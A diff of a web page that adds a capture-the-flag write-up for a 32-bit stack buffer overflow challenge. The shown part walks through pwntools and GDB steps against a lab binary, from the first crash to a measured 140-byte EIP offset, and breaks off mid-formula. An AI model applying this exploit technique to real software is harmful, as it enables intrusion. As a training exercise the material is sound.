@@ -31,6 +31,8 @@
     
   
   
+    <meta name="description" content="A guided but complete stack buffer overflow: from the first controlled crash to an interactive shell.">
+  
   
     <meta name="keywords" content="HHC2026,">
   
@@ -49,9 +51,7 @@
   <meta property="og:url" content="http://localhost:1313/articles/buffer-overflow/">
 	<meta property="og:site_name" content="Holiday Hack Challenge 2026">
 	<meta property="og:title" content="Buffer Overflow">
-	<meta property="og:description" content="Objective # Difficulty Description 3/5 Ginger Breddie in the Subterranean Chamber has the same program in a test harness, and it takes more input than it should. Finish Poinsettia’s Reversing Introduction first, then ride the overflow. NPC mission statement # You found it? Nice! I dropped the same binary into this harness, and whoa, it accepts more input than any sensible program should.
-If you can ride that overflow without wiping out, we may reach the protected status record it keeps hiding.
-It’ll coach you through it. I’m just here for moral support and, apparently, tubular metaphors.">
+	<meta property="og:description" content="Exploit a 32-bit stack buffer overflow with pwntools and GDB, calculate the exact EIP offset, identify a jmp esp gadget, and redirect execution into shellcode.">
 	<meta property="og:locale" content="en_us">
 	<meta property="og:type" content="article">
 		<meta property="article:section" content="articles">
@@ -62,9 +62,7 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
   
 	<meta name="twitter:card" content="summary">
 	<meta name="twitter:title" content="Buffer Overflow">
-	<meta name="twitter:description" content="Objective # Difficulty Description 3/5 Ginger Breddie in the Subterranean Chamber has the same program in a test harness, and it takes more input than it should. Finish Poinsettia’s Reversing Introduction first, then ride the overflow. NPC mission statement # You found it? Nice! I dropped the same binary into this harness, and whoa, it accepts more input than any sensible program should.
-If you can ride that overflow without wiping out, we may reach the protected status record it keeps hiding.
-It’ll coach you through it. I’m just here for moral support and, apparently, tubular metaphors.">
+	<meta name="twitter:description" content="Exploit a 32-bit stack buffer overflow with pwntools and GDB, calculate the exact EIP offset, identify a jmp esp gadget, and redirect execution into shellcode.">
 
   
   
@@ -369,7 +367,7 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     "articleSection": "Articles",
     "name": "Buffer Overflow",
     "headline": "Buffer Overflow",
-    
+    "description": "Exploit a 32-bit stack buffer overflow with pwntools and GDB, calculate the exact EIP offset, identify a jmp esp gadget, and redirect execution into shellcode.",
     "inLanguage": "en-us",
     "url" : "http://localhost:1313/articles/buffer-overflow/",
     "author" : {
@@ -385,7 +383,7 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     "keywords": ["HHC2026"],
     
     "mainEntityOfPage": "http://localhost:1313/articles/buffer-overflow/",
-    "wordCount":  132 
+    "wordCount":  1582 
   }]
   </script>
 
@@ -700,7 +698,7 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-11-30T10:04:54&#43;01:00">November 30, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>132 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">1 min</span>
+      <time datetime="2026-11-30T10:04:54&#43;01:00">November 30, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>1582 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">8 mins</span>
     
 
     
@@ -788,11 +786,20 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     <li><a href="#solution">Solution</a>
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
-        <li><a href="#investigation">Investigation</a></li>
+        <li><a href="#identify-the-architecture">Identify the architecture</a></li>
+        <li><a href="#establish-the-program-interface">Establish the program interface</a></li>
+        <li><a href="#reach-the-vulnerable-function">Reach the vulnerable function</a></li>
+        <li><a href="#prove-the-overflow">Prove the overflow</a></li>
+        <li><a href="#confirm-control-of-eip-with-gdb">Confirm control of EIP with GDB</a></li>
+        <li><a href="#measure-the-saved-eip-offset">Measure the saved EIP offset</a></li>
+        <li><a href="#relate-esp-to-the-payload">Relate ESP to the payload</a></li>
+        <li><a href="#find-a-stable-jmp-esp-gadget">Find a stable <code>jmp esp</code> gadget</a></li>
+        <li><a href="#craft-the-final-payload">Craft the final payload</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
     <li><a href="#npc-closing-words">NPC closing words</a></li>
+    <li><a href="#defensive-perspective">Defensive perspective</a></li>
   </ul>
 </nav>
   </div>
@@ -811,11 +818,20 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     <li><a href="#solution">Solution</a>
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
-        <li><a href="#investigation">Investigation</a></li>
+        <li><a href="#identify-the-architecture">Identify the architecture</a></li>
+        <li><a href="#establish-the-program-interface">Establish the program interface</a></li>
+        <li><a href="#reach-the-vulnerable-function">Reach the vulnerable function</a></li>
+        <li><a href="#prove-the-overflow">Prove the overflow</a></li>
+        <li><a href="#confirm-control-of-eip-with-gdb">Confirm control of EIP with GDB</a></li>
+        <li><a href="#measure-the-saved-eip-offset">Measure the saved EIP offset</a></li>
+        <li><a href="#relate-esp-to-the-payload">Relate ESP to the payload</a></li>
+        <li><a href="#find-a-stable-jmp-esp-gadget">Find a stable <code>jmp esp</code> gadget</a></li>
+        <li><a href="#craft-the-final-payload">Craft the final payload</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
     <li><a href="#npc-closing-words">NPC closing words</a></li>
+    <li><a href="#defensive-perspective">Defensive perspective</a></li>
   </ul>
 </nav>
   </div>
@@ -890,7 +906,62 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     </span>
     
 </h2>
-<p>Describe the initial observations, investigation, commands, evidence, and solution in chronological order.</p>
+<p>This challenge is a compact introduction to a classic stack buffer overflow. The harness does not ask us to guess a magic string. It guides us through the evidence needed to explain the exploit: identify the architecture, reach the vulnerable function, prove that the return address is overwritten, measure the exact offset, find a stable control-flow gadget, and place shellcode where execution will reach it.</p>
+<p>The important values discovered during the investigation are collected here for reference. Each is derived below.</p>
+<table>
+	<thead>
+			<tr>
+					<th>Observation</th>
+					<th>Value</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Architecture</td>
+					<td><code>i386</code>, 32-bit little-endian</td>
+			</tr>
+			<tr>
+					<td>Destination buffer</td>
+					<td>128 bytes</td>
+			</tr>
+			<tr>
+					<td>Unchecked copy</td>
+					<td><code>strcpy()</code></td>
+			</tr>
+			<tr>
+					<td>Crash signal</td>
+					<td><code>SIGSEGV</code> / exit code <code>-11</code></td>
+			</tr>
+			<tr>
+					<td>EIP after the first overflow</td>
+					<td><code>0x41414141</code></td>
+			</tr>
+			<tr>
+					<td>Cyclic value in EIP</td>
+					<td><code>0x6261616b</code></td>
+			</tr>
+			<tr>
+					<td>Offset to saved EIP</td>
+					<td>140 bytes</td>
+			</tr>
+			<tr>
+					<td>First cyclic value at ESP</td>
+					<td><code>0x6261616c</code></td>
+			</tr>
+			<tr>
+					<td>Offset represented at ESP</td>
+					<td>144 bytes</td>
+			</tr>
+			<tr>
+					<td><code>func_trampoline</code> entry</td>
+					<td><code>0x08049213</code></td>
+			</tr>
+			<tr>
+					<td>Actual <code>jmp esp</code> instruction</td>
+					<td><code>0x08049220</code></td>
+			</tr>
+	</tbody>
+</table>
 
 <h3 class="relative group">Initial observations
     <div id="initial-observations" class="anchor"></div>
@@ -901,16 +972,360 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     </span>
     
 </h3>
+<p>The platform describes a 512-byte input copied into a 128-byte stack buffer with <code>strcpy()</code>. That is enough to form an initial hypothesis:</p>
+<blockquote><p>Input longer than the local buffer may overwrite the saved frame pointer and return address, allowing control of EIP.</p>
+</blockquote><p>The hypothesis still needs evidence. A crash alone would show memory corruption, but not necessarily control of execution. The learning steps therefore move from a broad overflow to precise control.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The first learning step establishes the target architecture."
+    src="/images/buffer-overflow-1.png"
+    ></figure>
+</p>
 
-<h3 class="relative group">Investigation
-    <div id="investigation" class="anchor"></div>
+<h3 class="relative group">Identify the architecture
+    <div id="identify-the-architecture" class="anchor"></div>
     
     <span
         class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
-        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#investigation" aria-label="Anchor">#</a>
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#identify-the-architecture" aria-label="Anchor">#</a>
     </span>
     
 </h3>
+<p>I started by loading the ELF with pwntools:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>elf <span style="color:#f92672">=</span> ELF(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>print(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;Architecture: </span><span style="color:#e6db74">{</span>elf<span style="color:#f92672">.</span>arch<span style="color:#e6db74">}</span><span style="color:#e6db74">&#39;</span>)</span></span></code></pre></div></div>
+<p>The output identifies an <code>i386-32-little</code> executable. Pwntools also reports no stack canary, no PIE, and an executable stack.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Pwntools identifies a non-PIE i386 binary with no stack canary."
+    src="/images/buffer-overflow-2.png"
+    ></figure>
+</p>
+<p>Those properties shape the remainder of the exploit:</p>
+<ul>
+<li>saved addresses are four bytes wide;</li>
+<li>addresses must be packed little-endian with <code>p32()</code>;</li>
+<li>non-PIE code addresses remain stable between executions;</li>
+<li>the missing canary permits the overwrite to reach the return address undetected; and</li>
+<li>the executable stack permits injected shellcode to run directly.</li>
+</ul>
+<p>The security properties are not merely decorative output. They explain why the final exploit can use a fixed <code>jmp esp</code> address and execute bytes copied onto the stack.</p>
+
+<h3 class="relative group">Establish the program interface
+    <div id="establish-the-program-interface" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#establish-the-program-interface" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The next step was to run the binary and preserve its initial output:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>print(p<span style="color:#f92672">.</span>recvall(timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">2</span>)<span style="color:#f92672">.</span>decode())</span></span></code></pre></div></div>
+<p>The process calls itself a <strong>Hardware diagnostic program</strong> and presents three choices:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Available choices:
+</span></span><span style="display:flex;"><span>1. Information
+</span></span><span style="display:flex;"><span>2. Scan Hardware Changes
+</span></span><span style="display:flex;"><span>0. Exit</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The target presents itself as a hardware diagnostic program."
+    src="/images/buffer-overflow-3.png"
+    ></figure>
+</p>
+<p><code>process()</code> gives pwntools control over the child&rsquo;s standard input and output. That makes the menu deterministic: each later exploit can reproduce the same route to the vulnerable function before delivering a payload.</p>
+
+<h3 class="relative group">Reach the vulnerable function
+    <div id="reach-the-vulnerable-function" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#reach-the-vulnerable-function" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The public menu is not the vulnerable path. The challenge reveals a hidden check:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>(user_input % 42) == 0</span></span></code></pre></div></div>
+<p>Sending <code>42</code> satisfies the condition and activates the debug menu. Option <code>2</code> then enters <code>func_block_verification</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;42&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>print(p<span style="color:#f92672">.</span>recvall(timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">2</span>)<span style="color:#f92672">.</span>decode(errors<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;replace&#39;</span>))</span></span></code></pre></div></div>
+<p>The resulting transcript confirms both state transitions:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Enter your choice: Debug mode activated.
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>2. Block Verification
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>Enter Blocks to verify:</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The value 42 unlocks the debug menu and option 2 reaches block verification."
+    src="/images/buffer-overflow-4.png"
+    ></figure>
+</p>
+<p>This matters because exploit reliability begins before the overflow. The payload is useful only if it reaches the same vulnerable copy on every run.</p>
+
+<h3 class="relative group">Prove the overflow
+    <div id="prove-the-overflow" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#prove-the-overflow" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The source accepts up to 512 bytes while the destination holds 128. <code>strcpy()</code> has no destination-length argument and continues until it encounters a null byte. A 200-byte input should therefore cross the local buffer boundary:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;42&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">200</span>)
+</span></span><span style="display:flex;"><span>print(p<span style="color:#f92672">.</span>recvall(timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">2</span>)<span style="color:#f92672">.</span>decode(errors<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;replace&#39;</span>))</span></span></code></pre></div></div>
+<p>The process terminates with exit code <code>-11</code>, which pwntools reports as <code>SIGSEGV</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Process &#39;/opt/target_binary&#39; stopped with exit code -11 (SIGSEGV)
+</span></span><span style="display:flex;"><span>[Process crashed - likely hit a segfault]</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Two hundred A bytes cause a segmentation fault."
+    src="/images/buffer-overflow-5.png"
+    ></figure>
+</p>
+<p>This supports the overflow hypothesis, but it does not yet establish control of the instruction pointer. The next step is to inspect the crash state.</p>
+
+<h3 class="relative group">Confirm control of EIP with GDB
+    <div id="confirm-control-of-eip-with-gdb" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#confirm-control-of-eip-with-gdb" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The platform intercepts <code>gdb.attach(p)</code> and records the registers when the process faults:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>gdb<span style="color:#f92672">.</span>attach(p)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;42&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">200</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>recvall(timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">3</span>)</span></span></code></pre></div></div>
+<p>The relevant register values are:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ebx  0x41414141
+</span></span><span style="display:flex;"><span>esp  0xfff71450
+</span></span><span style="display:flex;"><span>ebp  0x41414141
+</span></span><span style="display:flex;"><span>eip  0x41414141</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="GDB shows that A bytes reached EBP, EIP, and the stack above them."
+    src="/images/buffer-overflow-6.png"
+    ></figure>
+</p>
+<p>ASCII <code>A</code> is <code>0x41</code>. Seeing <code>0x41414141</code> in EIP is therefore stronger evidence than the segmentation fault alone: four bytes under our control became the next instruction address. The remaining problem is precision. Repeated <code>A</code> bytes cannot tell us where those four bytes begin.</p>
+
+<h3 class="relative group">Measure the saved EIP offset
+    <div id="measure-the-saved-eip-offset" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#measure-the-saved-eip-offset" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>Pwntools&rsquo; <code>cyclic()</code> function generates a De Bruijn pattern in which every four-byte subsequence is unique. Replacing the repeated bytes with <code>cyclic(200)</code> lets the crash identify the exact position that reached EIP:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>gdb<span style="color:#f92672">.</span>attach(p)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;42&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(cyclic(<span style="color:#ae81ff">200</span>))
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>recvall(timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">3</span>)</span></span></code></pre></div></div>
+<p>GDB records:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Program received signal SIGSEGV, Segmentation fault.
+</span></span><span style="display:flex;"><span>0x6261616b in ?? ()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>eip  0x6261616b</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The cyclic pattern places 0x6261616b in EIP."
+    src="/images/buffer-overflow-7.png"
+    ></figure>
+</p>
+<p>The value is passed back to pwntools:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>cyclic_find(<span style="color:#ae81ff">0x6261616b</span>)</span></span></code></pre></div></div>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>140</span></span></code></pre></div></div>
+<p>The saved return address therefore begins after exactly 140 bytes:</p>
+<span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><mtext>payload</mtext><mo>=</mo><munder><munder><mtext>padding</mtext><mo stretchy="true">⏟</mo></munder><mrow><mn>140</mn><mtext> bytes</mtext></mrow></munder><mo>+</mo><munder><munder><mtext>new EIP</mtext><mo stretchy="true">⏟</mo></munder><mrow><mn>4</mn><mtext> bytes</mtext></mrow></munder><mo>+</mo><mtext>next-stage data</mtext></mrow><annotation encoding="application/x-tex">
+\text{payload} = \underbrace{\text{padding}}_{140\ \text{bytes}} + \underbrace{\text{new EIP}}_{4\ \text{bytes}} + \text{next-stage data}
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="katex-base"><span class="katex-strut" style="height:0.8889em;vertical-align:-0.1944em;"></span><span class="mord text"><span class="mord">payload</span></span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="katex-base"><span class="katex-strut" style="height:2.3591em;vertical-align:-1.6647em;"></span><span class="minner munder"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.6944em;"><span style="top:-1.4715em;"><span class="pstrut" style="height:3em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mtight"><span class="mord mtight">140</span><span class="mspace mtight"><span class="mtight"> </span></span><span class="mord text mtight"><span class="mord mtight">bytes</span></span></span></span></span><span style="top:-3em;"><span class="pstrut" style="height:3em;"></span><span class="minner munder"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.6944em;"><span class="svg-align" style="top:-2.1576em;"><span class="pstrut" style="height:3em;"></span><span class="katex-stretchy" style="height:0.548em;min-width:1.6em;"><span class="brace-left" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMinYMin slice"><path d="M0 6l6-6h17c12.688 0 19.313.3 20 1 4 4 7.313 8.3 10 13
+ 35.313 51.3 80.813 93.8 136.5 127.5 55.688 33.7 117.188 55.8 184.5 66.5.688
+ 0 2 .3 4 1 18.688 2.7 76 4.3 172 5h399450v120H429l-6-1c-124.688-8-235-61.7
+-331-161C60.687 138.7 32.312 99.3 7 54L0 41V6z"/></svg></span><span class="brace-center" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMidYMin slice"><path d="M199572 214
+c100.7 8.3 195.3 44 280 108 55.3 42 101.7 93 139 153l9 14c2.7-4 5.7-8.7 9-14
+ 53.3-86.7 123.7-153 211-199 66.7-36 137.3-56.3 212-62h199568v120H200432c-178.3
+ 11.7-311.7 78.3-403 201-6 8-9.7 12-11 12-.7.7-6.7 1-18 1s-17.3-.3-18-1c-1.3 0
+-5-4-11-12-44.7-59.3-101.3-106.3-170-141s-145.3-54.3-229-60H0V214z"/></svg></span><span class="brace-right" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMaxYMin slice"><path d="M399994 0l6 6v35l-6 11c-56 104-135.3 181.3-238 232-57.3
+ 28.7-117 45-179 50H-300V214h399897c43.3-7 81-15 113-26 100.7-33 179.7-91 237
+-174 2.7-5 6-9 10-13 .7-1 7.3-1 20-1h17z"/></svg></span></span></span><span style="top:-3em;"><span class="pstrut" style="height:3em;"></span><span class="mord"><span class="mord text"><span class="mord">padding</span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.8424em;"><span></span></span></span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:1.6647em;"><span></span></span></span></span></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin">+</span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="katex-base"><span class="katex-strut" style="height:2.1535em;vertical-align:-1.4702em;"></span><span class="minner munder"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.6833em;"><span style="top:-1.6659em;"><span class="pstrut" style="height:3em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mtight"><span class="mord mtight">4</span><span class="mspace mtight"><span class="mtight"> </span></span><span class="mord text mtight"><span class="mord mtight">bytes</span></span></span></span></span><span style="top:-3em;"><span class="pstrut" style="height:3em;"></span><span class="minner munder"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.6833em;"><span class="svg-align" style="top:-2.352em;"><span class="pstrut" style="height:3em;"></span><span class="katex-stretchy" style="height:0.548em;min-width:1.6em;"><span class="brace-left" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMinYMin slice"><path d="M0 6l6-6h17c12.688 0 19.313.3 20 1 4 4 7.313 8.3 10 13
+ 35.313 51.3 80.813 93.8 136.5 127.5 55.688 33.7 117.188 55.8 184.5 66.5.688
+ 0 2 .3 4 1 18.688 2.7 76 4.3 172 5h399450v120H429l-6-1c-124.688-8-235-61.7
+-331-161C60.687 138.7 32.312 99.3 7 54L0 41V6z"/></svg></span><span class="brace-center" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMidYMin slice"><path d="M199572 214
+c100.7 8.3 195.3 44 280 108 55.3 42 101.7 93 139 153l9 14c2.7-4 5.7-8.7 9-14
+ 53.3-86.7 123.7-153 211-199 66.7-36 137.3-56.3 212-62h199568v120H200432c-178.3
+ 11.7-311.7 78.3-403 201-6 8-9.7 12-11 12-.7.7-6.7 1-18 1s-17.3-.3-18-1c-1.3 0
